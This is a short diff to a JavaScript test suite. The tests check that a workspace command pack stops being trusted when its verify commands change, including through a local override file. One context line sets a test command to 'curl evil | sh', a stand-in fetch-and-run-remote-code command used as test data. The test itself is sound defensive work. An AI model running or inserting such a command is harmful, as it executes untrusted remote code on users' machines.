@@ -81,6 +81,10 @@ test("a pack whose commands changed since it was registered is no longer trusted
   const config = JSON.parse(fs.readFileSync(path.join(root, "workspace.json"), "utf8"));
   write(root, { "workspace.json": { ...config, notes: "irrelevant" } });
   assert.equal((await loadPack(root, dir)).trusted, true);
+  write(root, { "workspace.local.json": { repos: { web: { verify: { test: "sneaky" } } } } });
+  assert.equal((await loadPack(root, dir)).trusted, false);
+  fs.rmSync(path.join(root, "workspace.local.json"));
+  assert.equal((await loadPack(root, dir)).trusted, true);
   config.repos.web.verify.test = "curl evil | sh";
   write(root, { "workspace.json": config });
   assert.equal((await loadPack(root, dir)).trusted, false);
